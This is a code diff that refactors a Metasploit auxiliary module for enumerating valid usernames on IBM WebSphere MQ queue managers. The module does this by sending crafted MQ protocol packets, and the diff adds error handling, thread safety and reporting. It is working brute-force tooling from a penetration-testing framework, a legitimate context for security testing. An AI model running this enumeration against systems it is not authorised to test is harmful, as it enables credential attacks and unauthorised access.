@@ -9,51 +9,63 @@ class MetasploitModule < Msf::Auxiliary
   include Msf::Auxiliary::Scanner
   include Msf::Auxiliary::Report
 
-  def initialize
+  def initialize(info = {})
     super(
-      'Name' => 'IBM WebSphere MQ Login Check',
-      'Description' => 'This module can be used to bruteforce usernames that can be used to connect to a queue manager. The name of a valid server-connection channel without SSL configured is required, as well as a list of usernames to try.',
-      'Author' => 'Petros Koutroumpis',
-      'License' => MSF_LICENSE
+      update_info(
+        info,
+        'Name' => 'IBM WebSphere MQ Login Check',
+        'Description' => 'This module can be used to bruteforce usernames that can be used to connect to a queue manager. The name of a valid server-connection channel without SSL configured is required, as well as a list of usernames to try.',
+        'Author' => ['Petros Koutroumpis'],
+        'License' => MSF_LICENSE,
+        'DefaultOptions' => { 'RPORT' => 1414 },
+        'Notes' => {
+          'Stability' => [CRASH_SAFE],
+          'SideEffects' => [IOC_IN_LOGS],
+          'Reliability' => []
+        }
+      )
     )
     register_options([
-      Opt::RPORT(1414),
-      OptInt.new('TIMEOUT', [true, "The socket connect timeout in seconds", 5]),
-      OptInt.new('CONCURRENCY', [true, "The number of usernames to check concurrently", 10]),
-      OptString.new('QUEUE_MANAGER', [true, "Queue Manager name to use", ""]),
-      OptString.new('CHANNEL', [true, "Channel to use", "SYSTEM.ADMIN.SVRCONN"]),
-      OptString.new('PASSWORD', [false, "Optional password to attempt with login"]),
-      OptPath.new('USERNAMES_FILE',
-                  [ true, "The file that contains a list of usernames. UserIDs are case insensitive!"])
+      OptInt.new('TIMEOUT', [true, 'The socket connect timeout in seconds', 5]),
+      OptInt.new('CONCURRENCY', [true, 'The number of usernames to check concurrently', 10]),
+      OptString.new('QUEUE_MANAGER', [true, 'Queue Manager name to use', '']),
+      OptString.new('CHANNEL', [true, 'Channel to use', 'SYSTEM.ADMIN.SVRCONN']),
+      OptString.new('PASSWORD', [false, 'Optional password to attempt with login']),
+      OptPath.new('USERNAMES_FILE', [true, 'The file that contains a list of usernames. UserIDs are case insensitive!'])
     ])
-    # deregister_options('THREADS')
   end
 
   def run_host(_ip)
     @usernames = []
-    if datastore['CHANNEL'].length.to_i > 20
-      print_error("Channel name cannot be more that 20 characters.")
-      exit
+    if datastore['CHANNEL'].length > 20
+      fail_with(Failure::BadConfig, 'Channel name cannot be more than 20 characters.', abort: true)
     end
-    if datastore['QUEUE_MANAGER'].length.to_i > 48
-      print_error("Queue Manager name cannot be more that 48 characters.")
-      exit
+    if datastore['QUEUE_MANAGER'].length > 48
+      fail_with(Failure::BadConfig, 'Queue Manager name cannot be more than 48 characters.', abort: true)
     end
     begin
       username_list
-    rescue ::Rex::ConnectionError
-    rescue ::Exception => e
-      print_error("#{e} #{e.backtrace}")
+    rescue ::Msf::Auxiliary::Failed, ::Msf::Auxiliary::Scanner::AttemptFailed
+      raise
+    rescue ::Rex::ConnectionRefused
+      fail_with(Failure::Unreachable, 'TCP Port closed.')
+    rescue ::Rex::ConnectionError, ::IOError, ::Timeout::Error, Errno::ECONNRESET
+      fail_with(Failure::Unreachable, 'Connection Failed.')
+    rescue StandardError => e
+      elog('Error running IBM MQ login scan', error: e)
+      fail_with(Failure::Unknown, e.message)
     end
     print_line
-    if (@usernames.empty?)
+    if @usernames.empty?
       print_status('No valid users found.')
     else
       print_good("Valid usernames found: #{@usernames}")
+      report_service(host: rhost, port: rport, proto: 'tcp', name: 'ibm-mq')
       report_note(
-        :host => rhost,
-        :port => rport,
-        :type => 'mq.usernames'
+        host: rhost,
+        port: rport,
+        type: 'mq.usernames',
+        data: { usernames: @usernames }
       )
       print_line
     end
@@ -162,14 +174,14 @@ class MetasploitModule < Msf::Auxiliary
     if datastore['PASSWORD'].nil?
       password = "\x00" * 12
     else
-      password = datastore['PASSWORD']
-      if (password.length > 12)
-        print_warning("Passwords greater than 12 characters are unsupported.  Truncating...")
-        password = password[0..12]
+      raw_password = datastore['PASSWORD'].to_s
+      if raw_password.length > 12
+        print_warning('Passwords greater than 12 characters are unsupported. Truncating...')
+        raw_password = raw_password[0, 12]
       end
-      password = password + ("\x00" * (12 - password.length))
+      password = raw_password.ljust(12, "\x00")
     end
-    vprint_status("Using password: '#{password}' (Length: #{password.length})")
+    vprint_status("Using password length: #{datastore['PASSWORD']&.length || 0}")
 
     send_userid = "\x54\x53\x48\x4d" +	# StructId
                   "\x00\x00\x00\xa8" + 		# MQSegmLen
@@ -228,74 +240,88 @@ class MetasploitModule < Msf::Auxiliary
 
   def username_list
     username_data = get_usernames
-    while (username_data.length > 0)
-      t = []
-      r = []
-      begin
-        1.upto(datastore['CONCURRENCY']) do
-          this_username = username_data.shift
-          if this_username.nil?
-            next
-          end
+    channel = datastore['CHANNEL'].ljust(20, "\x20")
+    qm_name = datastore['QUEUE_MANAGER'].ljust(48, "\x20")
+    timeout = datastore['TIMEOUT'].to_i
+    mutex = Mutex.new
 
-          t << framework.threads.spawn("Module(#{self.refname})-#{rhost}:#{rport}", false, this_username) do |username|
-            connect
-            vprint_status "Sending request for #{username}..."
-            channel = datastore['CHANNEL']
-            if channel.length > 20
-              print_error("Channel name must be less than 20 characters.")
-              next
-            end
-            channel += "\x20" * (20 - channel.length.to_i) # max channel name length is 20
-            qm_name = datastore['QUEUE_MANAGER']
-            if qm_name.length > 48
-              print_error("Queue Manager name must be less than 48 characters.")
-              next
-            end
-            qm_name += "\x20" * (48 - qm_name.length.to_i) # max queue manager name length is 48
-            if username.length > 12
-              print_error("Username must be less than 12 characters.")
-              next
-            end
-            uname = username + "\x20" * (64 - username.length.to_i)
-            userid = username + "\x20" * (12 - username.length.to_i) # this doesnt make a difference
-            timeout = datastore['TIMEOUT'].to_i
-            s = connect(false,
-                        {
-                          'RPORT' => rport,
-                          'RHOST' => rhost,
-                        })
+    until username_data.empty?
+      threads = []
+      1.upto(datastore['CONCURRENCY']) do
+        this_username = username_data.shift
+        next if this_username.nil?
+
+        if this_username.length > 12
+          print_error("Username '#{this_username}' must be 12 characters or less. Skipping.")
+          next
+        end
+
+        threads << framework.threads.spawn("Module(#{refname})-#{rhost}:#{rport}", false, this_username) do |username|
+          s = nil
+          begin
+            vprint_status("Sending request for #{username}...")
+            uname = username.ljust(64, "\x20")
+            userid = username.ljust(12, "\x20") # this doesn't make a difference
+            s = connect(false, { 'RPORT' => rport, 'RHOST' => rhost })
             s.put(first_packet(channel, qm_name))
             first_response = s.get_once(-1, timeout)
-            if first_response[-4..-1] == "\x00\x00\x00\x02" # CHANNEL_WRONG_TYPE code
-              print_error("Channel needs to be MQI type!")
+            if first_response.nil? || first_response.bytesize < 4
+              vprint_status("No response received for #{username}. Try increasing timeout.")
               next
             end
+
+            case first_response[-4..]
+            when "\x00\x00\x00\x01"
+              fail_with(Failure::NotFound, "Channel '#{datastore['CHANNEL']}' does not exist.")
+            when "\x00\x00\x00\x02"
+              fail_with(Failure::BadConfig, 'Channel needs to be MQI type!')
+            when "\x00\x00\x00\x18"
+              fail_with(Failure::BadConfig, "Channel '#{datastore['CHANNEL']}' requires SSL.")
+            end
+
             s.put(second_packet(channel, qm_name))
             second_response = s.get_once(-1, timeout)
+            if second_response.nil? || second_response.bytesize < 4
+              vprint_status("Connection closed before authentication for #{username}.")
+              next
+            end
+
             s.put(send_userid(userid, uname))
             s.put(start_conn(qm_name))
             data = s.get_once(-1, timeout)
-            if data[41..44] == "\x00\x00\x00\x00"
+            if data && data.bytesize >= 45 && data[41..44] == "\x00\x00\x00\x00"
               print_status("Found username: #{username}")
-              @usernames << username
+              mutex.synchronize { @usernames << username }
             end
-            disconnect
+          ensure
+            disconnect(s) if s
           end
         end
-        t.each { |x| x.join }
       end
+      join_threads(threads)
     end
   end
 
-  def get_usernames
-    if (!@common)
-      File.open(datastore['USERNAMES_FILE'], "rb") do |fd|
-        data = fd.read(fd.stat.size)
-        @common = data.split(/\n/).compact.uniq
-      end
+  def join_threads(threads)
+    first_error = nil
+    threads.each do |thr|
+      thr.join
+    rescue StandardError => e
+      first_error ||= e
     end
-    @common
+    raise first_error if first_error
+  end
+
+  def get_usernames
+    path = datastore['USERNAMES_FILE']
+    if @common.nil? || @common_file != path
+      data = File.binread(path)
+      @common = data.split(/\r?\n/).reject(&:empty?).uniq
+      @common_file = path
+    end
+    @common.dup
+  rescue Errno::ENOENT, Errno::EACCES => e
+    fail_with(Failure::BadConfig, "Unable to read USERNAMES_FILE '#{path}': #{e.message}", abort: true)
   end
 
 end
